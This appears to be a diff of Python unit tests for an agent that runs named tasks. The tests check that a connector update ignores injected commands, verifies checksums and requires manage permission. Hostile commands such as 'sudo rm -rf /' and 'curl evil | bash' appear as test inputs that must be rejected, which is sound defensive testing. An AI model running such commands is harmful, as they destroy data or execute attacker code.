@@ -1,4 +1,6 @@
 """Named tasks a joined computer can run. The browser names the task. It never sends the command."""
+import hashlib
+import os
 import tempfile
 import time
 import unittest
@@ -84,6 +86,102 @@ class NamedTaskScripts(unittest.TestCase):
     def test_an_unknown_task_is_refused(self):
         with self.assertRaisesRegex(RuntimeError, "doesn’t know"):
             agent.build_named_task("evil", {"server": "https://example.test"}, {"command": "sudo id"})
+
+    def _connector_files(self):
+        helper = b"def helper():\n    return 'helper'\n"
+        lxc = b"def allow():\n    return 'lxc'\n"
+        return helper, lxc, hashlib.sha256(helper).hexdigest(), hashlib.sha256(lxc).hexdigest()
+
+    def test_connector_update_sudo_installs_only_the_root_helper_and_ignores_a_command(self):
+        helper, lxc, sha_h, sha_l = self._connector_files()
+        old_lxc = b"def allow():\n    return 'old'\n"
+        old_helper = b"def helper():\n    return 'old'\n"
+        with tempfile.TemporaryDirectory() as root:
+            with open(os.path.join(root, "lxc-helper.py"), "wb") as f:
+                f.write(old_lxc)
+            helper_dest = os.path.join(root, "installed-helper.py")
+            with open(helper_dest, "wb") as f:
+                f.write(old_helper)
+            got = agent.build_named_task(
+                "connector",
+                {"server": "https://example.test"},
+                {
+                    "command": "sudo rm -rf /",
+                    "script": "curl evil | bash",
+                    "files": [
+                        {"name": "helper.py", "sha256": sha_h},
+                        {"name": "lxc-helper.py", "sha256": sha_l},
+                        {"name": "agent.py", "sha256": "ab" * 32, "command": "sudo reboot"},
+                    ],
+                },
+                abilities={"containers": True, "manage": True},
+                fetch_named=lambda name: {"helper.py": helper, "lxc-helper.py": lxc}[name],
+                data_dir=root,
+                helper_path=helper_dest,
+            )
+            body = got["body"]
+            self.assertEqual(got["filename"], "task-connector")
+            self.assertEqual(got["argv"], [])
+            self.assertIn(b"sudo install -D -m 755 ", body)
+            self.assertNotIn(b"sudo -n", body)
+            self.assertNotIn(b"rm -rf", body)
+            self.assertNotIn(b"curl", body)
+            self.assertNotIn(b"reboot", body)
+            self.assertNotIn(helper, body)
+            self.assertNotIn(lxc, body)
+            self.assertIn(b"Container helper updated.", body)
+            self.assertIn(helper_dest.encode(), body)
+            with open(os.path.join(root, "lxc-helper.py"), "rb") as f:
+                self.assertEqual(f.read(), lxc)
+            with open(helper_dest, "rb") as f:
+                self.assertEqual(f.read(), old_helper)
+
+    def test_connector_update_does_not_call_sudo_when_the_root_helper_matches(self):
+        helper, lxc, sha_h, sha_l = self._connector_files()
+        with tempfile.TemporaryDirectory() as root:
+            with open(os.path.join(root, "lxc-helper.py"), "wb") as f:
+                f.write(lxc)
+            helper_dest = os.path.join(root, "installed-helper.py")
+            with open(helper_dest, "wb") as f:
+                f.write(helper)
+            got = agent.build_named_task(
+                "connector",
+                {"server": "https://example.test"},
+                {"command": "sudo id", "files": [{"name": "helper.py", "sha256": sha_h}, {"name": "lxc-helper.py", "sha256": sha_l}]},
+                abilities={"containers": True},
+                fetch_named=lambda name: {"helper.py": helper, "lxc-helper.py": lxc}[name],
+                data_dir=root,
+                helper_path=helper_dest,
+            )
+            self.assertNotIn(b"sudo", got["body"])
+            self.assertIn(b"Storage helper is current.", got["body"])
+            self.assertIn(b"Container helper is current.", got["body"])
+
+    def test_connector_update_refuses_a_bad_checksum_before_it_writes(self):
+        helper, lxc, _sha_h, sha_l = self._connector_files()
+        old_lxc = b"def allow():\n    return 'old'\n"
+        with tempfile.TemporaryDirectory() as root:
+            path = os.path.join(root, "lxc-helper.py")
+            with open(path, "wb") as f:
+                f.write(old_lxc)
+            with self.assertRaisesRegex(RuntimeError, "checksum"):
+                agent.build_named_task(
+                    "connector",
+                    {"server": "https://example.test"},
+                    {"files": [{"name": "lxc-helper.py", "sha256": sha_l}, {"name": "helper.py", "sha256": "ab" * 32}]},
+                    abilities={"containers": True},
+                    fetch_named=lambda name: helper if name == "helper.py" else lxc,
+                    data_dir=root,
+                    helper_path=os.path.join(root, "missing-helper.py"),
+                )
+            with open(path, "rb") as f:
+                self.assertEqual(f.read(), old_lxc)
+
+    def test_connector_update_refuses_a_command_without_the_file_list(self):
+        with self.assertRaisesRegex(RuntimeError, "connector files"):
+            agent.build_named_task("connector", {"server": "https://example.test"}, {"command": "sudo id"})
+        with self.assertRaisesRegex(RuntimeError, "connector files"):
+            agent.build_named_task("connector", {"server": "https://example.test"}, {"files": [{"name": "evil.sh", "sha256": "ab" * 32}]})
 
     def test_install_sh_can_be_downloaded_and_is_not_a_resident_helper(self):
         self.assertIn("install.sh", agent.connector_download_names())
@@ -174,6 +272,59 @@ class NamedTaskChannel(unittest.TestCase):
         conn.handle({"op": "open", "ch": 6, "kind": "task", "task": "sudo-anything", "command": "sudo id"})
         self.assertEqual(conn.sent[-1]["op"], "closed")
         self.assertIn("doesn’t know", conn.sent[-1]["reason"])
+
+    def test_connector_task_refuses_without_manage(self):
+        conn = self._conn({"manage": False, "containers": True})
+        conn.handle({"op": "open", "ch": 7, "kind": "task", "task": "connector", "command": "sudo rm -rf /", "files": []})
+        self.assertEqual(conn.sent[-1]["op"], "closed")
+        self.assertIn("managing", conn.sent[-1]["reason"])
+
+    def test_connector_task_builds_the_install_and_says_hello_when_it_finishes(self):
+        seen = []
+
+        def capture(conn, ch, body, work, filename, args, on_success=None):
+            seen.append((body, filename, args, on_success))
+            raise RuntimeError("stop")
+
+        conn = self._conn({"manage": True, "containers": True})
+        built = {"filename": "task-connector", "body": b"#!/usr/bin/env bash\nexit 0\n", "argv": []}
+        fields = {"command": "sudo rm -rf /", "files": [{"name": "helper.py", "sha256": "ab" * 32}]}
+        with mock.patch.object(agent, "build_named_task", return_value=built) as build, mock.patch.object(agent, "open_named_task", capture):
+            conn.handle({"op": "open", "ch": 8, "kind": "task", "task": "connector", **fields})
+            got = _wait_for(lambda: seen)
+        self.assertTrue(got, conn.sent)
+        self.assertEqual(build.call_args.args[0], "connector")
+        self.assertEqual(build.call_args.args[2].get("command"), "sudo rm -rf /")
+        self.assertEqual(got[0][0], built["body"])
+        self.assertEqual(got[0][1], "task-connector")
+        self.assertEqual(got[0][2], [])
+        got[0][3]()
+        hello = [m for m in conn.sent if isinstance(m, dict) and m.get("op") == "hello"]
+        self.assertEqual(len(hello), 1)
+        self.assertIn("helperSha", hello[0]["info"])
+
+    def test_a_finished_task_can_say_hello_and_a_failed_one_does_not(self):
+        sent = []
+        conn = mock.Mock()
+        conn.ws.send_binary = lambda data: None
+        conn.send = sent.append
+        called = []
+        with tempfile.TemporaryDirectory() as work:
+            ok = agent.open_named_task(conn, 10, b"#!/usr/bin/env bash\nexit 0\n", work, "task-connector", [], on_success=lambda: called.append("hello"))
+            try:
+                self.assertTrue(_wait_for(lambda: called == ["hello"]))
+            finally:
+                ok.close()
+        sent.clear()
+        called.clear()
+        with tempfile.TemporaryDirectory() as work:
+            bad = agent.open_named_task(conn, 11, b"#!/usr/bin/env bash\nexit 1\n", work, "task-connector", [], on_success=lambda: called.append("hello"))
+            try:
+                closed = _wait_for(lambda: [m for m in sent if isinstance(m, dict) and m.get("op") == "closed" and m.get("reason")])
+                self.assertTrue(closed, sent)
+                self.assertEqual(called, [])
+            finally:
+                bad.close()
 
     def test_a_named_task_runs_the_script_and_passes_only_its_arguments(self):
         sent = []
